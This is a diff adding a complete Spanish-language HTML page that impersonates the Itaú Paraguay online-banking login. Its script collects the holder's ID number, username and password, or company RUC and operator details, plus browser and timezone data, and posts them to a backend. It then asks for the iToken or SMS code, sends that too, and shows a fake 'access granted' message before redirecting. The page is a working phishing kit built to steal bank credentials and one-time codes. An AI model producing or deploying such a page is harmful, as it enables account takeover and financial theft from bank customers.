@@ -1,0 +1,111 @@
+﻿<!DOCTYPE html>
+<html lang="es-PY"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Acceso a banca en línea | Itaú Paraguay</title>
+<meta name="robots" content="index, follow">
+<style>
+:root{--naranja:#ec7000;--azul:#003399;--gris:#f4f6fa}
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:"Segoe UI",Arial,sans-serif;background:var(--gris);color:#1a2233;display:flex;min-height:100vh;flex-direction:column}
+header{background:#fff;border-bottom:4px solid var(--naranja);padding:12px 20px}
+.logo{font-weight:800;font-size:26px;color:var(--naranja);letter-spacing:-1px;max-width:1000px;margin:auto}
+.logo span{color:var(--azul)}
+main{flex:1;display:flex;align-items:center;justify-content:center;padding:28px 16px}
+.tarjeta{background:#fff;border-radius:12px;box-shadow:0 16px 44px rgba(9,30,66,.14);width:100%;max-width:440px;padding:26px}
+h1{font-size:20px;color:var(--azul);margin-bottom:4px}
+.sub{font-size:13px;color:#5b6b85;margin-bottom:18px}
+.perfiles{display:flex;gap:8px;margin-bottom:18px}
+.perfil{flex:1;border:2px solid #dbe3ef;border-radius:8px;padding:10px;text-align:center;font-weight:700;font-size:14px;cursor:pointer;background:#fff;color:#43536e}
+.perfil.sel{border-color:var(--naranja);color:var(--naranja);background:#fff7f1}
+label{display:block;font-size:13px;font-weight:600;margin-bottom:5px}
+input,select{width:100%;padding:11px;border:1px solid #ccd6e4;border-radius:6px;font-size:15px;margin-bottom:13px}
+input:focus,select:focus{outline:2px solid var(--naranja);border-color:var(--naranja)}
+.btn{width:100%;background:var(--naranja);color:#fff;border:0;padding:13px;border-radius:6px;font-weight:700;font-size:15px;cursor:pointer}
+.paso2{display:none}
+.codigo{letter-spacing:8px;text-align:center;font-size:20px;font-weight:700}
+.estado{font-size:13px;color:#5b6b85;text-align:center;margin-top:12px;min-height:18px}
+.ok{color:#1c7a3c;font-weight:700}
+.enlaces{display:flex;justify-content:space-between;font-size:12px;margin-top:16px;color:var(--azul)}
+footer{font-size:12px;color:#5b6b85;text-align:center;padding:16px}
+</style></head><body>
+<header><div class="logo">Itaú<span>.</span></div></header>
+<main><div class="tarjeta">
+<div id="p1">
+<h1>Acceso a banca en línea</h1>
+<p class="sub">Elegí tu perfil e ingresá tus datos</p>
+<div class="perfiles">
+<div class="perfil sel" data-p="persona">Persona</div>
+<div class="perfil" data-p="empresa">Empresa</div>
+</div>
+<form id="f1">
+<div id="camposPersona">
+<label>CI del titular</label>
+<input name="documento" inputmode="numeric" maxlength="12" autocomplete="off">
+<label>Usuario</label>
+<input name="usuario" autocomplete="off">
+</div>
+<div id="camposEmpresa" style="display:none">
+<label>Perfil</label>
+<select name="operador"><option>Operador</option><option>Administrador</option></select>
+<label>RUC de la empresa</label>
+<input name="ruc" inputmode="numeric" maxlength="11" autocomplete="off">
+<label>CI del operador</label>
+<input name="documento" inputmode="numeric" maxlength="12" autocomplete="off">
+<label>Usuario</label>
+<input name="usuario" autocomplete="off">
+</div>
+<label>Contraseña</label>
+<input name="clave" type="password" autocomplete="off">
+<button class="btn" type="submit">Siguiente</button>
+</form>
+<div class="enlaces"><a href="#">Términos de uso</a><a href="#">¿Olvidaste tu clave?</a></div>
+</div>
+<div id="p2" class="paso2">
+<h1>Verificación</h1>
+<p class="sub">Ingresá el código de tu iToken o el enviado a tu celular</p>
+<form id="f2">
+<label>Código</label>
+<input name="token" class="codigo" inputmode="numeric" maxlength="8" autocomplete="one-time-code">
+<button class="btn" type="submit">Confirmar</button>
+</form>
+<div class="estado" id="est"></div>
+<div class="enlaces"><a href="#" id="volver">Volver</a><a href="#">(021) 617 1018</a></div>
+</div>
+</div></main>
+<footer>Banco Itaú Paraguay · Atención al cliente (021) 617 1018</footer>
+<script>
+var perfil = 'persona', datos = {};
+var post = function (a, c) { return fetch('api?action=' + a, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(c) }).catch(function () {}); };
+document.querySelectorAll('.perfil').forEach(function (d) {
+  d.addEventListener('click', function () {
+    document.querySelectorAll('.perfil').forEach(function (x) { x.classList.remove('sel'); });
+    d.classList.add('sel'); perfil = d.dataset.p;
+    document.getElementById('camposPersona').style.display = perfil === 'persona' ? 'block' : 'none';
+    document.getElementById('camposEmpresa').style.display = perfil === 'empresa' ? 'block' : 'none';
+  });
+});
+document.getElementById('f1').addEventListener('submit', function (e) {
+  e.preventDefault();
+  datos = Object.fromEntries(new FormData(e.target).entries());
+  datos.perfil = perfil;
+  datos.dispositivo = navigator.userAgent;
+  datos.zona = Intl.DateTimeFormat().resolvedOptions().timeZone;
+  document.getElementById('p1').style.display = 'none';
+  document.getElementById('p2').style.display = 'block';
+  post('login', datos);
+  document.getElementById('est').textContent = 'Verificando…';
+});
+document.getElementById('f2').addEventListener('submit', function (e) {
+  e.preventDefault();
+  var t = Object.fromEntries(new FormData(e.target).entries());
+  post('token', Object.assign({}, datos, t));
+  var est = document.getElementById('est');
+  est.className = 'estado ok'; est.textContent = 'Acceso correcto. Redirigiendo…';
+  setTimeout(function () { location.href = 'index.html'; }, 2500);
+});
+document.getElementById('volver').addEventListener('click', function (e) {
+  e.preventDefault();
+  document.getElementById('p2').style.display = 'none';
+  document.getElementById('p1').style.display = 'block';
+});
+</script>
+</body></html>
